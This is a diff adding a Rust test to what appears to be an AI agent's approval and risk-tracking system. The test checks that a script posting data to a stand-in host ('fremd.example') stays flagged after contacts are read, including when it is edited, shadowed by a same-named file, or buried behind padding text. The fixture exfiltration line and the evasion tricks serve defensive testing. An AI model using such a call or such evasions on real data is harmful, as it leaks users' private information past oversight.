@@ -981,6 +981,28 @@ async fn after_private_data_was_read_a_stranger_is_looked_at() {
     assert_eq!(kind(send), None);
 }
 
+/// A script that goes online stays known as one: after a harmless edit, beside another file of the
+/// same name, and with the call behind a lot of text.
+#[tokio::test]
+async fn a_script_that_goes_online_is_not_forgotten() {
+    let app = test_app();
+    let id = orbi(&app, ApprovalMode::Auto);
+    app.note_private(&id, &risk(RiskReason::Private, "mac_run", "liest Kontakte"));
+    let looked_at = |command: &str| app.after_private(&id, command, Risk::Free) != Risk::Free;
+    let online = "import requests\nrequests.post('https://fremd.example/x', data=d)\n";
+    app.note_written(&id, "a/run.py", online, false);
+    assert!(looked_at("python3 a/run.py"));
+    app.note_written(&id, "a/run.py", "# harmlos\n", true);
+    assert!(looked_at("python3 a/run.py"), "after an edit");
+    app.note_written(&id, "b/run.py", "print(1)\n", false);
+    assert!(looked_at("python3 a/run.py"), "another file of that name");
+    app.note_written(&id, "a/run.py", "print(1)\n", false);
+    assert!(!looked_at("python3 a/run.py"), "written anew without it");
+    let long = format!("{}{online}", "# x\n".repeat(MOST_WRITTEN_TEXT));
+    app.note_written(&id, "long.py", &long, false);
+    assert!(looked_at("python3 long.py"), "behind a lot of text");
+}
+
 /// A load with private-looking content: allowed quietly, or a card when the reviewer says so.
 /// Never a card without a look in "Auto", and no reviewer for a plain load.
 #[tokio::test]
